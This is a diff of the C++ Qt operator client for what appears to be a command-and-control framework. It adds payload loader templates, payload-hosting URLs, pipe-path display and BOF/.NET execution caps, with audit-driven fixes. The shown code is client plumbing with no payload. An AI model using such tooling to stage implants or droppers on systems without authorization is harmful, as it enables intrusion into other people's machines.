-                    .value(QStringLiteral("path"))
-                    .toString();
-            if (!path.isEmpty()) {
-                m_agentCwd.insert(taskAgent, path);
-                if (taskAgent == m_selectedAgentId) {
-                    m_commandCwd = path;
-                    updateCommandPrompt();
-                }
-            }
+        if (displayStdout.isEmpty() && stderrText.isEmpty() &&
+            !(hasExitCode && exitCode != 0)) {
+            // A failed task with no output still carries its
+            // [task failed] marker; only a DONE task with nothing prints
+            // the placeholder (audit §2.3).
+            text += failed ? QString() : QStringLiteral("(no output)\n");
         }
     } else {
-        text += QStringLiteral("status: done | exit code: %1\n")
-                    .arg(obj.contains(QStringLiteral("exit_code")) &&
-                                 !obj.value(QStringLiteral("exit_code")).isNull()
-                             ? QString::number(obj.value(QStringLiteral("exit_code")).toInt())
-                             : QStringLiteral("(none)"));
+        // Jobs view: the task's status is the headline, not a hardcoded
+        // "done" (audit §2.3).
+        text += QStringLiteral("status: %1 | exit code: %2\n")
+                    .arg(status.isEmpty() ? QStringLiteral("unknown") : status,
+                         hasExitCode ? QString::number(exitCode)
+                                     : QStringLiteral("(none)"));
         if (!displayStdout.isEmpty()) {
             text += QStringLiteral("stdout:\n%1\n").arg(displayStdout);
         }
@@ -3891,20 +4992,52 @@ void MainWindow::showTaskResult(const QJsonObject &task, const QJsonValue &resul
     if (!dataB64.isEmpty()) {
         text += QStringLiteral("data_b64: %1 character(s)\n").arg(dataB64.size());
     }
-    appendAgentLog(taskAgent, text);
+    // The task's own completion time stamps the block (audit §6.6:
+    // historical output stamped with "now" made multi-day audit output
+    // ambiguous). The successful-`cd` working-directory update lives in
+    // the task_complete handler (onWsEvent), not here: it must run for
+    // EVERY completion — including one issued by another client, whose
+    // result never reaches this rendering path (audit §3.2).
+    appendAgentLogAt(taskAgent, resultStamp(task), text, kLogInfo);
+}
+
+// The display timestamp for a task result: the task's OWN completion
+// time when the server carries one, in local time, with the date
+// whenever the result is not from today. Empty/invalid falls back to the
+// live "now" stamp (the live-console format).
+QString MainWindow::resultStamp(const QJsonObject &task) const
+{
+    const QString completed =
+        task.value(QStringLiteral("completed_at")).toString();
+    if (completed.isEmpty()) {
+        return QDateTime::currentDateTime().toString(QStringLiteral("HH:mm:ss"));
+    }
+    const QDateTime when = QDateTime::fromString(completed, Qt::ISODate);
+    if (!when.isValid()) {
+        return QDateTime::currentDateTime().toString(QStringLiteral("HH:mm:ss"));
+    }
+    const QDateTime local = when.toLocalTime();
+    const QDateTime today = QDateTime::currentDateTime();
+    return local.date() == today.date()
+               ? local.toString(QStringLiteral("HH:mm:ss"))
+               : local.toString(QStringLiteral("yyyy-MM-dd HH:mm:ss"));
 }
 
 // Downloads tab Save… gesture: ask for a local path (suggested from the
-// download's filename) and stream the stored bytes into it. The write
-// result lands via ApiClient::fileSaved (console line + status message).
-void MainWindow::saveDownload(qint64 downloadId, const QString &suggestedName)
+// download's filename) and stream the stored bytes into it. The row's
+// recorded size/sha256 verify the transfer before the atomic commit
+// (audit §5.3); the write result lands via ApiClient::fileSaved (console
+// line + status message + event-log row).
+void MainWindow::saveDownload(qint64 downloadId, const QString &suggestedName,
+                              qint64 expectedSize,
+                              const QString &expectedSha256)
 {
     const QString path = QFileDialog::getSaveFileName(
         this, QStringLiteral("Save download"), suggestedName);
     if (path.isEmpty()) {
         return;
     }
-    m_api.downloadFile(downloadId, path);
+    m_api.downloadFile(downloadId, path, expectedSize, expectedSha256);
 }
 
 // ------------------------------------------------------------------ payloads
@@ -3941,7 +5074,7 @@ void MainWindow::populatePayloadsTable(const QJsonArray &payloads)
     int row = 0;
     for (const QJsonValue &value : payloads) {
         const QJsonObject payload = value.toObject();
-        const qint64 id = static_cast<qint64>(payload.value(QStringLiteral("id")).toDouble());
+        const qint64 id = jsonId(payload.value(QStringLiteral("id")));
 
         auto *idItem = new QTableWidgetItem(QString::number(id));
         idItem->setData(Qt::UserRole, QString::number(id));
@@ -3977,8 +5110,11 @@ void MainWindow::populatePayloadsTable(const QJsonArray &payloads)
                                  new QTableWidgetItem(payload.value(QStringLiteral("artifact")).toString()));
         m_payloadsTable->setItem(row, 4,
                                  new QTableWidgetItem(payload.value(QStringLiteral("arch")).toString()));
+        const QString payloadPipe = payload.value(QStringLiteral("pipe_path")).toString();
         m_payloadsTable->setItem(row, 5,
-                                 new QTableWidgetItem(payload.value(QStringLiteral("host")).toString()));
+                                 new QTableWidgetItem(payloadPipe.isEmpty()
+                                     ? payload.value(QStringLiteral("host")).toString()
+                                     : payloadPipe));
         // kill_date is null unless the build asked for one.
         const QJsonValue killDate = payload.value(QStringLiteral("kill_date"));
         m_payloadsTable->setItem(row, 6,
@@ -3989,11 +5125,174 @@ void MainWindow::populatePayloadsTable(const QJsonArray &payloads)
                                  new QTableWidgetItem(payload.value(QStringLiteral("status")).toString()));
         m_payloadsTable->setItem(
             row, 8,
-            new QTableWidgetItem(QString::number(payload.value(QStringLiteral("size")).toDouble(), 'f', 0)));
+            new QTableWidgetItem(QString::number(jsonId(payload.value(QStringLiteral("size"))))));
         m_payloadsTable->setItem(row, 9,
                                  new QTableWidgetItem(payload.value(QStringLiteral("created_at")).toString()));
         row++;
     }
+    // The rows are new: the row-change tracker must not skip the
+    // re-selection's console line (audit §7.4).
+    m_lastRows.insert(m_payloadsTable, -1);
+}
+
+// ---------------------------------------------------------------- loaders
+//
+// Stored, editable loader templates (docs/protocol.md "Loaders"): Crinja/
+// Jinja text rendered around a bin payload at download/hosting time. The
+// list is metadata-only; the editor fetches the body with getLoader.
+
+void MainWindow::refreshLoaders()
+{
+    if (!m_api.isConfigured()) {
+        return;
+    }
+    m_api.listLoaders();
+    m_api.loaderVariables();
+}
+
+void MainWindow::onLoadersReceived(const QJsonArray &loaders)
+{
+    m_loaders = loaders;
+    populateLoadersTable(loaders);
+}
+
+void MainWindow::onLoaderVariablesReceived(const QJsonArray &variables)
+{
+    m_loaderVariables = variables;
+}
+
+static QJsonObject loaderRecordAt(QTableWidget *table)
+{
+    if (!table || table->currentRow() < 0) {
+        return {};
+    }
+    QTableWidgetItem *item = table->item(table->currentRow(), 0);
+    return item ? item->data(Qt::UserRole + 1).toJsonObject() : QJsonObject();
+}
+
+void MainWindow::populateLoadersTable(const QJsonArray &loaders)
+{
+    m_loadersTable->setRowCount(static_cast<int>(loaders.size()));
+    int row = 0;
+    for (const QJsonValue &value : loaders) {
+        const QJsonObject loader = value.toObject();
+        const qint64 id = jsonId(loader.value(QStringLiteral("id")));
+        auto *idItem = new QTableWidgetItem(QString::number(id));
+        idItem->setData(Qt::UserRole, QString::number(id));
+        idItem->setData(Qt::UserRole + 1, QVariant::fromValue(loader));
+        m_loadersTable->setItem(row, 0, idItem);
+        m_loadersTable->setItem(row, 1,
+                                new QTableWidgetItem(loader.value(QStringLiteral("name")).toString()));
+        m_loadersTable->setItem(row, 2,
+                                new QTableWidgetItem(loader.value(QStringLiteral("kind")).toString()));
+        m_loadersTable->setItem(row, 3,
+                                new QTableWidgetItem(QString::number(jsonId(loader.value(QStringLiteral("size"))))));
+        m_loadersTable->setItem(row, 4,
+                                new QTableWidgetItem(loader.value(QStringLiteral("created_at")).toString()));
+        m_loadersTable->setItem(row, 5,
+                                new QTableWidgetItem(loader.value(QStringLiteral("updated_at")).toString()));
+        row++;
+    }
+}
+
+void MainWindow::addLoader()
+{
+    if (!requireConnection(statusMessageSink(), m_api.isConfigured())) {
+        return;
+    }
+    LoaderEditorDialog dialog(m_loaderVariables, QString(), QString(), QString(), this);
+    if (dialog.exec() == QDialog::Accepted) {
+        m_api.createLoader(dialog.fields());
+    }
+}
+
+void MainWindow::editLoader()
+{
+    const QJsonObject loader = loaderRecordAt(m_loadersTable);
+    if (!requireSelection(statusMessageSink(), !loader.isEmpty(),
+                          QStringLiteral("a loader template"))) {
+        return;
+    }
+    // The list is metadata-only; the editor opens when the body arrives.
+    m_api.getLoader(jsonId(loader.value(QStringLiteral("id"))));
+}
+
+void MainWindow::deleteLoader()
+{
+    const QJsonObject loader = loaderRecordAt(m_loadersTable);
+    if (!requireSelection(statusMessageSink(), !loader.isEmpty(),
+                          QStringLiteral("a loader template"))) {
+        return;
+    }
+    const qint64 id = jsonId(loader.value(QStringLiteral("id")));
+    if (confirmDestructive(this, QStringLiteral("Delete loader template"),
+                            QStringLiteral("Delete loader template %1 (%2)?")
+                                .arg(loader.value(QStringLiteral("name")).toString())
+                                .arg(id))) {
+        m_api.deleteLoader(id);
+    }
+}
+
+QJsonObject MainWindow::chooseLoader()
+{
+    if (m_loaders.isEmpty()) {
+        showStatusMessage(QStringLiteral("no loader templates — add one in the Loaders tab"),
+                          kStatusNoticeMs);
+        return {};
+    }
+    QStringList names;
+    for (const QJsonValue &value : m_loaders) {
+        const QJsonObject loader = value.toObject();
+        names << QStringLiteral("%1 (%2)")
+                     .arg(loader.value(QStringLiteral("name")).toString(),
+                          loader.value(QStringLiteral("kind")).toString());
+    }
+    bool ok = false;
+    const QString picked = QInputDialog::getItem(this, QStringLiteral("Use loader template"),
+                                                 QStringLiteral("Template:"), names, 0, false, &ok);
+    if (!ok) {
+        return {};
+    }
+    const int index = names.indexOf(picked);
+    return index >= 0 ? m_loaders.at(index).toObject() : QJsonObject();
+}
+
+void MainWindow::downloadPayloadWithLoader()
+{
+    const QJsonObject payload = selectedPayload();
+    if (!requireSelection(statusMessageSink(), !payload.isEmpty(),
+                          QStringLiteral("a payload"))) {
+        return;
+    }
+    if (payload.value(QStringLiteral("artifact")).toString() != QLatin1String("bin")) {
+        showStatusMessage(QStringLiteral("loader rendering requires a bin payload"),
+                          kStatusNoticeMs);
+        return;
+    }
+    const QString status = payload.value(QStringLiteral("status")).toString();
+    if (status != QLatin1String("ready")) {
+        showStatusMessage(QStringLiteral("payload not downloadable: %1").arg(status),
+                          kStatusNoticeMs);
+        return;
+    }
+    const QJsonObject loader = chooseLoader();
+    if (loader.isEmpty()) {
+        return;
+    }
+    // Suggest the server's rendered file name: payload base + loader kind.
+    QString suggested = payload.value(QStringLiteral("name")).toString();
+    const int dot = suggested.lastIndexOf(QLatin1Char('.'));
+    if (dot > 0) {
+        suggested = suggested.left(dot);
+    }
+    suggested += QLatin1Char('.') + loader.value(QStringLiteral("kind")).toString();
+    const QString path = QFileDialog::getSaveFileName(
+        this, QStringLiteral("Save rendered loader"), suggested);
+    if (path.isEmpty()) {
+        return;
+    }
+    m_api.downloadPayloadWithLoader(jsonId(payload.value(QStringLiteral("id"))),
+                                    jsonId(loader.value(QStringLiteral("id"))), path);
 }
 
 void MainWindow::generatePayload(const QString &preselectListenerId)
@@ -4037,8 +5336,11 @@ void MainWindow::downloadPayload()
     if (path.isEmpty()) {
         return;
     }
-    const qint64 id = payload.value(QStringLiteral("id")).toVariant().toLongLong();
-    m_api.downloadPayload(id, path);
+    const qint64 id = jsonId(payload.value(QStringLiteral("id")));
+    // The record's size verifies the transfer (audit §5.3); the payload
+    // record carries no digest, so the size check is the bound here.
+    const qint64 expectedSize = jsonId(payload.value(QStringLiteral("size")));
+    m_api.downloadPayload(id, path, expectedSize);
 }
 
 void MainWindow::deletePayload()
@@ -4081,11 +5383,46 @@ void MainWindow::configureHosting()
     if (!requireConnection(statusMessageSink(), m_api.isConfigured())) {
         return;
     }
-    HostingDialog dialog(this);
-    dialog.setHosting(m_hosting, m_host);
+    // The settings must be LOADED before the editor opens (audit §6.13):
+    // setHosting() substitutes defaults for every absent field, so
+    // opening the dialog while the initial fetch is still in flight (or
+    // after it failed) would let the defaults overwrite the real
+    // settings on OK — disabling the socket and clearing the token.
+    if (m_hosting.isEmpty()) {
+        m_api.fetchHosting();
+        showStatusMessage(QStringLiteral("hosting settings not loaded — "
+                                         "refetching, try again"),
+                          kStatusNoticeMs);
+        return;
+    }
+    HostingDialog dialog(this, m_bindAddresses);
+    dialog.setHosting(m_hosting, m_baseUrl.host());
     if (dialog.exec() == QDialog::Accepted) {
         m_api.updateHosting(dialog.fields());
     }
+}
+
+// The hosting download URL for a payload: built with QUrlQuery (the token
+// is percent-encoded — a token carrying "&", "#", "=", "+", "%" or a
+// space used to corrupt the query or 401) and a bracketed IPv6 host.
+static QString hostingUrlFor(const QJsonObject &hosting,
+                             const QString &connectedHost, qint64 payloadId)
+{
+    QUrl url;
+    url.setScheme(QStringLiteral("http"));
+    url.setHost(hostingReachableHost(hosting, connectedHost));
+    url.setPort(hosting.value(QStringLiteral("port")).toInt());
+    url.setPath(hosting.value(QStringLiteral("path")).toString());
+    QUrlQuery query;
+    query.addQueryItem(QStringLiteral("payload_id"),
+                       payloadId > 0 ? QString::number(payloadId)
+                                     : QStringLiteral("<id>"));
+    const QString token = hosting.value(QStringLiteral("token")).toString();
+    if (!token.isEmpty()) {
+        query.addQueryItem(QStringLiteral("token"), token);
+    }
+    url.setQuery(query);
+    return url.toString();
 }
 
 void MainWindow::copyHostingUrl()
@@ -4103,18 +5440,37 @@ void MainWindow::copyHostingUrl()
                           kStatusNoticeMs);
         return;
     }
-    QString url = QStringLiteral("http://%1:%2%3?payload_id=%4")
-                      .arg(hostingReachableHost(m_hosting, m_host))
-                      .arg(m_hosting.value(QStringLiteral("port")).toInt())
-                      .arg(m_hosting.value(QStringLiteral("path")).toString())
-                      .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                           'f', 0));
-    const QString token = m_hosting.value(QStringLiteral("token")).toString();
-    if (!token.isEmpty()) {
-        url += QStringLiteral("&token=") + token;
+    // The URL is only worth copying for a READY payload and while the
+    // socket is actually serving (audit §6.7): the old code copied
+    // building/failed payloads' URLs and stayed silent while hosting was
+    // off or down.
+    const QString status = payload.value(QStringLiteral("status")).toString();
+    if (status != QLatin1String("ready")) {
+        showStatusMessage(QStringLiteral("payload not downloadable: %1").arg(status),
+                          kStatusNoticeMs);
+        return;
     }
+    const QString url =
+        hostingUrlFor(m_hosting, m_baseUrl.host(),
+                      jsonId(payload.value(QStringLiteral("id"))));
     QApplication::clipboard()->setText(url);
-    notifyHostingUrlCopied(url);
+    // The console line redacts the token (audit §1.6: the full secret
+    // should not ride log lines); the clipboard gets the real URL.
+    QString display = url;
+    const int tokenAt = display.indexOf(QStringLiteral("token="));
+    if (tokenAt >= 0) {
+        int end = display.indexOf(QLatin1Char('&'), tokenAt);
+        if (end < 0) {
+            end = display.size();
+        }
+        display.replace(tokenAt, end - tokenAt, QStringLiteral("token=<redacted>"));
+    }
+    notifyHostingUrlCopied(display);
+    if (!m_hosting.value(QStringLiteral("listening")).toBool()) {
+        showStatusMessage(QStringLiteral("hosting is not listening — the URL "
+                                         "works once it is up"),
+                          kStatusNoticeMs);
+    }
 }
 
 void MainWindow::onHostingUpdated(const QJsonObject &hosting)
@@ -4136,7 +5492,7 @@ void MainWindow::applyHostingUpdate(const QJsonObject &hosting, bool announce)
     // URL lives in the status label tooltip / Copy hosting URL); an
     // empty bind falls back to the connected host.
     const QString bind = hosting.value(QStringLiteral("bind")).toString().trimmed();
-    const QString endpoint = bind.isEmpty() ? hostingReachableHost(hosting, m_host) : bind;
+    const QString endpoint = bind.isEmpty() ? hostingReachableHost(hosting, m_baseUrl.host()) : bind;
     const int port = hosting.value(QStringLiteral("port")).toInt();
 
     const QString bindError = hosting.value(QStringLiteral("bind_error")).toString();
@@ -4174,7 +5530,7 @@ void MainWindow::updateHostingStatusLabel()
             m_hostingServerLabel->setText(QStringLiteral("| PldSrv: On"));
             m_hostingServerLabel->setToolTip(
                 QStringLiteral("Payload hosting: http://%1:%2%3?payload_id=<id>")
-                    .arg(hostingReachableHost(m_hosting, m_host))
+                    .arg(hostingReachableHost(m_hosting, m_baseUrl.host()))
                     .arg(port)
                     .arg(path));
             m_hostingServerLabel->show();
@@ -4198,7 +5554,10 @@ void MainWindow::updateHostingStatusLabel()
         m_hostingStatusLabel->setToolTip(bindError);
         return;
     }
-    if (m_hosting.value(QStringLiteral("enabled")).toBool()) {
+    // The label reflects the LIVE socket state, not just the enabled
+    // setting (audit §6.7): "hosting: on" based only on `enabled` lied
+    // whenever the socket was down or had failed to bind.
+    if (m_hosting.value(QStringLiteral("listening")).toBool()) {
         const int port = m_hosting.value(QStringLiteral("port")).toInt();
         const QString path = m_hosting.value(QStringLiteral("path")).toString();
         // The label shows the configured bind address so a change is
@@ -4207,19 +5566,19 @@ void MainWindow::updateHostingStatusLabel()
         // connected host — see hostingReachableHost).
         const QString bind = m_hosting.value(QStringLiteral("bind")).toString().trimmed();
         const QString labelHost = bind.isEmpty()
-            ? (m_host.isEmpty() ? QStringLiteral("server") : m_host)
+            ? (m_baseUrl.host().isEmpty() ? QStringLiteral("server")
+                                          : m_baseUrl.host())
             : bind;
         m_hostingStatusLabel->setText(
             QStringLiteral("hosting: on — %1:%2%3").arg(labelHost).arg(port).arg(path));
-        QString tip = QStringLiteral("http://%1:%2%3?payload_id=<id>")
-                          .arg(hostingReachableHost(m_hosting, m_host))
-                          .arg(port)
-                          .arg(path);
-        const QString token = m_hosting.value(QStringLiteral("token")).toString();
-        if (!token.isEmpty()) {
-            tip += QStringLiteral("&token=") + token;
-        }
-        m_hostingStatusLabel->setToolTip(tip);
+        m_hostingStatusLabel->setToolTip(
+            hostingUrlFor(m_hosting, m_baseUrl.host(), 0));
+    } else if (m_hosting.value(QStringLiteral("enabled")).toBool()) {
+        m_hostingStatusLabel->setText(
+            QStringLiteral("hosting: on (socket down)"));
+        m_hostingStatusLabel->setToolTip(
+            QStringLiteral("enabled, but the socket is not serving "
+                           "(bind error or rebinding)"));
     } else {
         m_hostingStatusLabel->setText(QStringLiteral("hosting: off"));
         m_hostingStatusLabel->setToolTip(
@@ -4244,6 +5603,13 @@ void MainWindow::onPayloadRowChanged(int row, int)
     if (row < 0) {
         return;
     }
+    // Column-only moves within the same row are not new selections (the
+    // old code repeated the console message on every cell click —
+    // audit §7.4).
+    if (m_lastRows.value(m_payloadsTable, -1) == row) {
+        return;
+    }
+    m_lastRows.insert(m_payloadsTable, row);
     const QJsonObject payload = selectedPayload();
     if (payload.isEmpty()) {
         return;
@@ -4253,16 +5619,9 @@ void MainWindow::onPayloadRowChanged(int row, int)
         const QString log = payload.value(QStringLiteral("log")).toString();
         if (!log.isEmpty()) {
             appendConsole(QStringLiteral("build log for payload %1 (tail):\n%2")
-                              .arg(QString::number(payload.value(QStringLiteral("id")).toDouble(),
-                                                   'f', 0))
+                              .arg(QString::number(jsonId(payload.value(QStringLiteral("id")))))
                               .arg(log));
         }
-    } else if (status == QLatin1String("ready") &&
-               payload.value(QStringLiteral("artifact")).toString() ==
-                   QLatin1String("ps1")) {
-        appendConsole(QStringLiteral("ps1 dropper ready — download it and run it on "
-                                     "the target (the implant is embedded in the "
-                                     "script)"));
     }
 }
 
@@ -4288,10 +5647,19 @@ void MainWindow::showPayloadsMenu(const QPoint &pos)
     auto *downloadAction = menu.addAction(QStringLiteral("Download"));
     connect(downloadAction, &QAction::triggered, this,
             &MainWindow::downloadPayload);
+    // Loader rendering: the same payload through a Loaders-tab template
+    // (bin payloads only — the server rejects other artifacts).
+    auto *downloadLoaderAction = menu.addAction(QStringLiteral("Download with loader..."));
+    downloadLoaderAction->setToolTip(QStringLiteral(
+        "Render this payload's bin blob through a loader template and save "
+        "the result (bin payloads only)"));
+    connect(downloadLoaderAction, &QAction::triggered, this,
+            &MainWindow::downloadPayloadWithLoader);
     auto *hostingUrlAction = menu.addAction(QStringLiteral("Copy hosting URL"));
     hostingUrlAction->setToolTip(QStringLiteral(
         "The payload-hosting URL for this payload (the server's second "
-        "HTTP surface — see the Payload hosting... button)"));
+        "HTTP surface — see the Payload hosting... button). Append "
+        "&loader_id=<id> to render a template instead."));
     connect(hostingUrlAction, &QAction::triggered, this,
             &MainWindow::copyHostingUrl);
     auto *deleteAction = menu.addAction(QStringLiteral("Delete"));
@@ -4387,9 +5755,14 @@ void MainWindow::showPayloadDetails(const QJsonObject &payload)
 
     auto *form = new QFormLayout;
     // One selectable, word-wrapped label per field so any value can be
-    // copied out of the dialog.
+    // copied out of the dialog. PLAIN TEXT format (audit §6.10): the
+    // record's values are server/implant-provided and are not
+    // HTML-safe — QLabel's rich-text auto-detection would render a
+    // "<b>" in a name as formatting (and load markup-referenced
+    // resources).
     const auto addField = [form](const QString &field, const QString &value) {
         auto *label = new QLabel(value);
+        label->setTextFormat(Qt::PlainText);
         label->setTextInteractionFlags(Qt::TextSelectableByMouse);
         label->setWordWrap(true);
         form->addRow(field, label);
@@ -4417,11 +5790,19 @@ void MainWindow::showPayloadDetails(const QJsonObject &payload)
     addField(QStringLiteral("Created"), payload.value(QStringLiteral("created_at")).toString());
 
     addSection(QStringLiteral("Build config"));
-    addField(QStringLiteral("Callback"),
-             QStringLiteral("%1:%2")
-                 .arg(payload.value(QStringLiteral("host")).toString())
-                 .arg(QString::number(payload.value(QStringLiteral("port")).toDouble(),
-                                      'f', 0)));
+    if (transport == QLatin1String("smb") ||
+        !payload.value(QStringLiteral("pipe_path")).toString().isEmpty()) {
+        const QString pipe = payload.value(QStringLiteral("pipe_path")).toString();
+        addField(QStringLiteral("Pipe path"),
+                 pipe.isEmpty() ? payload.value(QStringLiteral("host")).toString()
+                                : pipe);
+    } else {
+        addField(QStringLiteral("Callback"),
+                 QStringLiteral("%1:%2")
+                     .arg(payload.value(QStringLiteral("host")).toString())
+                     .arg(QString::number(payload.value(QStringLiteral("port")).toDouble(),
+                                          'f', 0)));
+    }
     addField(QStringLiteral("Transport"),
              dnsDomain.isEmpty() ? transport
                                  : QStringLiteral("%1 (zone: %2)").arg(transport, dnsDomain));
@@ -4464,6 +5845,14 @@ void MainWindow::showPayloadDetails(const QJsonObject &payload)
     dialog.exec();
 }
 
+// The Docs menu's dialog: a modal DocsDialog parked on *topic* (the
+// menu's two actions address the overview and the command table).
+void MainWindow::showDocs(int topic)
+{
+    DocsDialog dialog(this, topic);
+    dialog.exec();
+}
+
 // ------------------------------------------------------- artifact libraries
 //
 // The BOFs and Dotnet tabs (docs/protocol.md "BOFs"/"Dotnet") are the
@@ -4487,6 +5876,9 @@ MainWindow::ArtifactLibrary MainWindow::bofLibrary()
     lib.commandWord = QStringLiteral("bof");
     lib.runHint = QStringLiteral("'bof %1' on the selected implant");
     lib.recordNoun = QStringLiteral("object");
+    // The server's BOF cap (docs/protocol.md: 1 MiB decoded), enforced
+    // client-side BEFORE the read+base64 copy (audit §5.2).
+    lib.maxBytes = 1024 * 1024;
     lib.upload = [this](const QString &name, const QByteArray &raw) {
         // The server enforces name uniqueness and the 1 MiB cap for BOFs
         // (docs/protocol.md "BOFs"); rejections surface as apiError lines.
@@ -4496,7 +5888,7 @@ MainWindow::ArtifactLibrary MainWindow::bofLibrary()
     lib.runCommand = [this](const QJsonObject &bof) {
         // `bof <id>` — a COFF object carries no execution mode.
         return QStringLiteral("bof %1")
-            .arg(QString::number(bof.value(QStringLiteral("id")).toDouble(), 'f', 0));
+            .arg(QString::number(jsonId(bof.value(QStringLiteral("id")))));
     };
     return lib;
 }
@@ -4513,6 +5905,10 @@ MainWindow::ArtifactLibrary MainWindow::dotnetLibrary(const QString &mode)
     lib.commandWord = QStringLiteral("dotnet");
     lib.runHint = QStringLiteral("'dotnet inline %1' (or subproc) on the selected implant");
     lib.recordNoun = QStringLiteral("file");
+    // No server-side cap (docs/protocol.md "Dotnet"); the bound only
+    // keeps a gigantic pick from exhausting the client before upload
+    // (audit §5.2).
+    lib.maxBytes = 512LL * 1024 * 1024;
     lib.upload = [this](const QString &name, const QByteArray &raw) {
         // Name uniqueness is enforced server-side per (name, .NET version);
         // .NET uploads have NO size cap (docs/protocol.md "Dotnet").
@@ -4526,8 +5922,7 @@ MainWindow::ArtifactLibrary MainWindow::dotnetLibrary(const QString &mode)
         // "Dotnet"). The id is unambiguous even when several versions of
         // one tool name are stored.
         return QStringLiteral("dotnet %1 %2")
-            .arg(mode, QString::number(dotnet.value(QStringLiteral("id")).toDouble(),
-                                                 'f', 0));
+            .arg(mode, QString::number(jsonId(dotnet.value(QStringLiteral("id")))));
     };
     return lib;
 }
@@ -4541,7 +5936,7 @@ void MainWindow::populateArtifactTable(QTableWidget *table, const QJsonArray &re
     int row = 0;
     for (const QJsonValue &value : records) {
         const QJsonObject record = value.toObject();
-        const qint64 id = static_cast<qint64>(record.value(QStringLiteral("id")).toDouble());
+        const qint64 id = jsonId(record.value(QStringLiteral("id")));
 
         auto *idItem = new QTableWidgetItem(QString::number(id));
         idItem->setData(Qt::UserRole, QString::number(id));
@@ -4556,8 +5951,7 @@ void MainWindow::populateArtifactTable(QTableWidget *table, const QJsonArray &re
         table->setItem(row, 2, new QTableWidgetItem(sha));
         table->setItem(
             row, 3,
-            new QTableWidgetItem(QString::number(record.value(QStringLiteral("size")).toDouble(),
-                                                 'f', 0)));
+            new QTableWidgetItem(QString::number(jsonId(record.value(QStringLiteral("size"))))));
         table->setItem(row, 4,
                          new QTableWidgetItem(record.value(QStringLiteral("created_at")).toString()));
         if (includeDotnetVersion) {
@@ -4568,6 +5962,9 @@ void MainWindow::populateArtifactTable(QTableWidget *table, const QJsonArray &re
         }
         row++;
     }
+    // The rows are new: the row-change tracker must not skip the
+    // re-selection's debug line (audit §7.4).
+    m_lastRows.insert(table, -1);
 }
 
 // The selected record's full row — it rides along on column 0's
@@ -4585,10 +5982,13 @@ QJsonObject MainWindow::selectedArtifactRecord(QTableWidget *table)
     return item->data(Qt::UserRole + 1).toJsonObject();
 }
 
-// Upload flow: connection guard → file pick → read → empty check → API
-// call → "uploading..." notice. The per-resource parts (dialog title and
-// filter, empty-file wording, the API call itself) all live in the
-// descriptor.
+// Upload flow: connection guard → file pick → size cap → checked read →
+// empty check → API call → "uploading..." notice. The per-resource parts
+// (dialog title and filter, empty-file wording, the cap, the API call
+// itself) all live in the descriptor. Read failures and cap breaches get
+// the persistent record too (audit §6.9: a transient status alone is
+// easy to miss), and the local digest is recorded for the upload
+// confirmation's sha256 comparison (audit §5.3).
 void MainWindow::uploadArtifact(const ArtifactLibrary &lib)
 {
     if (!requireConnection(statusMessageSink(), m_api.isConfigured())) {
@@ -4599,23 +5999,70 @@ void MainWindow::uploadArtifact(const ArtifactLibrary &lib)
     if (path.isEmpty()) {
         return;
     }
+    const QFileInfo info{path};
+    if (!info.exists() || !info.isFile()) {
+        appendConsole(QStringLiteral("not a file: %1").arg(path));
+        recordClientEvent(QStringLiteral("upload"),
+                          QStringLiteral("not a file: %1").arg(path),
+                          /*bad=*/true);
+        showStatusMessage(QStringLiteral("not a file: %1").arg(path),
+                          kStatusErrorMs);
+        return;
+    }
+    // Enforce the cap BEFORE the read+base64 copy (audit §5.2): the old
+    // flow read and encoded the whole file, then let the server reject
+    // it — a multi-gigabyte pick could exhaust the client first.
+    if (lib.maxBytes > 0 && info.size() > lib.maxBytes) {
+        const QString message =
+            QStringLiteral("%1 too large: %2 bytes (cap %3)")
+                .arg(lib.displayName)
+                .arg(info.size())
+                .arg(lib.maxBytes);
+        appendConsole(message);
+        recordClientEvent(QStringLiteral("upload"), message, /*bad=*/true);
+        showStatusMessage(message, kStatusErrorMs);
+        return;
+    }
     QFile file{path};
     if (!file.open(QIODevice::ReadOnly)) {
-        showStatusMessage(QStringLiteral("could not read %1").arg(path),
-                          kStatusNoticeMs);
+        const QString message = QStringLiteral("could not read %1: %2")
+                                    .arg(path, file.errorString());
+        appendConsole(message);
+        recordClientEvent(QStringLiteral("upload"), message, /*bad=*/true);
+        showStatusMessage(message, kStatusErrorMs);
         return;
     }
     const QByteArray raw = file.readAll();
+    const QFile::FileError readError = file.error();
     file.close();
-    if (raw.isEmpty()) {
-        showStatusMessage(lib.emptyFileMessage, kStatusNoticeMs);
+    if (readError != QFile::NoError) {
+        // A failed/partial read used to ride a success upload (audit
+        // §5.2): the old code never checked QFile::error().
+        const QString message = QStringLiteral("could not read %1: %2")
+                                    .arg(path, file.errorString());
+        appendConsole(message);
+        recordClientEvent(QStringLiteral("upload"), message, /*bad=*/true);
+        showStatusMessage(message, kStatusErrorMs);
         return;
     }
-    // Name after the file. Rejections — duplicate name/version pairs, and for
-    // BOFs the 1 MiB cap (.NET has none; docs/protocol.md) — surface as
-    // apiError lines from the API client.
-    lib.upload(QFileInfo{path}.fileName(), raw);
-    showStatusMessage(QStringLiteral("uploading %1...").arg(QFileInfo{path}.fileName()),
+    if (raw.isEmpty()) {
+        appendConsole(lib.emptyFileMessage);
+        recordClientEvent(QStringLiteral("upload"), lib.emptyFileMessage,
+                          /*bad=*/true);
+        showStatusMessage(lib.emptyFileMessage, kStatusErrorMs);
+        return;
+    }
+    // Name after the file. Rejections — duplicate name/version pairs, and
+    // for BOFs the 1 MiB cap (.NET has none; docs/protocol.md) — surface
+    // as apiError lines from the API client. The local digest is recorded
+    // for the confirmation's sha256 comparison (audit §5.3).
+    const QString name = QFileInfo{path}.fileName();
+    m_uploadHashes.insert(
+        name,
+        QString::fromLatin1(
+            QCryptographicHash::hash(raw, QCryptographicHash::Sha256).toHex()));
+    lib.upload(name, raw);
+    showStatusMessage(QStringLiteral("uploading %1...").arg(name),
                       kStatusNoticeMs);
 }
 
@@ -4644,7 +6091,7 @@ void MainWindow::deleteArtifact(const ArtifactLibrary &lib)
     if (!requireSelection(statusMessageSink(), !record.isEmpty(), lib.selectedWhat)) {
         return;
     }
-    const qint64 id = static_cast<qint64>(record.value(QStringLiteral("id")).toDouble());
+    const qint64 id = jsonId(record.value(QStringLiteral("id")));
     if (confirmDestructive(
             this, QStringLiteral("Delete %1").arg(lib.displayName),
             QStringLiteral("Delete %1 %2 (%3)? Tasks referencing "
@@ -4665,17 +6112,21 @@ void MainWindow::onArtifactRowChanged(const ArtifactLibrary &lib, int row)
     if (row < 0) {
         return;
     }
+    // Column-only moves within the same row are not new selections (the
